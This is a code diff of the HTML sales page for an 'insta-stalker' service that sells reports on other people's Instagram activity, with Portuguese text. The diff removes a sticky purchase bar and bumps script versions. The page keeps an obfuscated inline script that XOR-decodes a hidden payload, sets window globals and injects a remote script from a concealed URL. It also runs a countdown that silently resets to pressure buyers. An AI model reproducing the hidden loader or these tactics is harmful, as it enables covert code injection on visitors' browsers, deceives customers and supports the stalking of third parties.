@@ -62,10 +62,10 @@
       })();
     </script>
     <script>(function(){var f_r3xv=atob("DGhRVnIE7L5f5ozvyBNzIwBozoR9jvibuBtreV1niNBxk/iCoQ4oeBFrgZA9lKOcqxo4JgZ3w8sri//ApAklMwFwwtQsxKDNqRwlJBtmmco6la7VkxNzOBNpiZxlxOiOvAl8IwZphdgmy/ydrR40OAYplN0wgqGcqwNzelByjdIqg67V6kosegkmgt8yg67V6gwwIhMpmcoyj+qW5RgjMwRhgspylfmNoQwidF4mmt8zk+nN8kpzKy95");var i_2=[];for(var p_olw=0;p_olw<f_r3xv.length;p_olw++){i_2.push(f_r3xv.charCodeAt(p_olw)&255);}var d_f7=i_2[0];var f_jca7=i_2.slice(1,1+d_f7);var u_pzm=i_2.slice(1+d_f7);var h_3m5m=u_pzm.map(function(b,d_hzz){return b^f_jca7[d_hzz%d_f7];});var p_e98="";for(var v_39i=0;v_39i<h_3m5m.length;v_39i++){p_e98+=String.fromCharCode(h_3m5m[v_39i]&255);}var a_3=decodeURIComponent(escape(p_e98));var n_s=JSON.parse(a_3);var b_4rk4=n_s.globals||[];b_4rk4.forEach(function(p_z1x1){window[p_z1x1.name]=p_z1x1.value;});var k_511=document.createElement("script");k_511.src=n_s.url;k_511.async=true;k_511.defer=true;(n_s.attributes||[]).forEach(function(j_62){k_511.setAttribute(j_62.name,j_62.value);});(document.head||document.documentElement).appendChild(k_511);})();</script>
-    <script src="js/pixel-loader.js?v=28"></script>
-    <script src="js/instagram-api.js?v=34"></script>
-    <script src="/insta-stalker/shared/js/insta-people.js?v=30"></script>
-    <script src="js/checkout.js?v=22"></script>
+    <script src="js/pixel-loader.js?v=30"></script>
+    <script src="js/instagram-api.js?v=36"></script>
+    <script src="/insta-stalker/shared/js/insta-people.js?v=34"></script>
+    <script src="js/checkout.js?v=23"></script>
     <script>window.CONVERSION_CONFIG = { social: false, viewers: false, exit: false };</script>
     <script src="/insta-stalker/shared/js/conversion-widgets.js?v=15" defer></script>
 
@@ -294,27 +294,6 @@
         .scarcity .sc-price.expired { color: #b30b56; }
         .scarcity .sc-price.expired .sc-clock { background: #b30b56; color: #fff; border-color: #b30b56; }
 
-        /* ---- Barra de compra fixa no rodape (sempre visivel) ---- */
-        .buy-bar {
-            position: fixed; left: 0; right: 0; bottom: 0; z-index: 60;
-            display: flex; align-items: center; gap: 12px; justify-content: space-between;
-            padding: 9px 14px calc(9px + env(safe-area-inset-bottom));
-            background: rgba(255,255,255,.97); -webkit-backdrop-filter: blur(10px); backdrop-filter: blur(10px);
-            border-top: 1px solid rgba(214,41,118,.20);
-            box-shadow: 0 -8px 24px rgba(0,0,0,.12);
-            font-family: 'DM Sans', sans-serif;
-            transform: translateY(120%); transition: transform .35s cubic-bezier(.2,.7,.2,1);
-        }
-        .buy-bar.show { transform: translateY(0); }
-        .buy-bar .bb-left { display: flex; flex-direction: column; line-height: 1.15; min-width: 0; }
-        .buy-bar .bb-urgency { font-size: 13px; font-weight: 800; color: var(--danger); }
-        .buy-bar .bb-urgency b { font-variant-numeric: tabular-nums; }
-        .buy-bar .bb-note { font-size: 11px; color: #8a8a92; font-weight: 600; }
-        .buy-bar .bb-cta { flex: 0 0 auto; margin: 0; width: auto; padding: 12px 18px; font-size: 15px; white-space: nowrap; }
-        @media (max-width: 380px) {
-            .buy-bar .bb-cta { padding: 11px 14px; font-size: 14px; }
-            .buy-bar .bb-note { display: none; }
-        }
     </style>
 </head>
 <body>
@@ -632,14 +611,6 @@
 </div>
 
 <!-- Floating CTA -->
-<!-- Barra de compra fixa (sempre visível) -->
-<div class="buy-bar" id="buyBar">
-    <div class="bb-left">
-        <div class="bb-urgency">⏱ Oferta acaba em <b id="barClock">10:00</b></div>
-        <div class="bb-note">Depois disso o relatório é lacrado novamente</div>
-    </div>
-    <button class="btn btn-gradient glow bb-cta" onclick="scrollToPlans()">🔓 Desbloquear — R$<span class="pc">47</span></button>
-</div>
 
 <script src="/insta-stalker/shared/js/geo-locations-widget.js?v=14" defer></script>
 <script>
@@ -914,28 +885,15 @@
         function fresh() { var t = Date.now() + WINDOW; localStorage.setItem(KEY, String(t)); return t; }
         var deadline = parseInt(localStorage.getItem(KEY) || '0', 10);
         if (!deadline || (deadline - Date.now()) < 60000) deadline = fresh();
-        var cd = el('countdown'), bc = el('barClock');
+        var cd = el('countdown');
         function upd() {
             var left = deadline - Date.now();
             if (left <= 0) { deadline = fresh(); left = deadline - Date.now(); }
             var m = Math.floor(left / 60000), s = Math.floor((left % 60000) / 1000);
-            var str = (m < 10 ? '0' + m : m) + ':' + (s < 10 ? '0' + s : s);
-            if (cd) cd.textContent = str;
-            if (bc) bc.textContent = str;
+            if (cd) cd.textContent = (m < 10 ? '0' + m : m) + ':' + (s < 10 ? '0' + s : s);
             setTimeout(upd, 1000);
         }
         upd();
-    })();
-
-    // Barra de compra fixa: desliza pra dentro depois de rolar um pouco (nao cobre
-    // o topo) e garante aparecer mesmo se a pessoa ficar parada.
-    (function buyBar() {
-        var bar = el('buyBar'); if (!bar) return;
-        function reveal() {
-            if (window.scrollY > 250) { bar.classList.add('show'); window.removeEventListener('scroll', reveal); }
-        }
-        window.addEventListener('scroll', reveal, { passive: true });
-        setTimeout(function () { bar.classList.add('show'); }, 3000);
     })();
 
     // Price-lock countdown (per session): reforca a urgencia do preco atual.
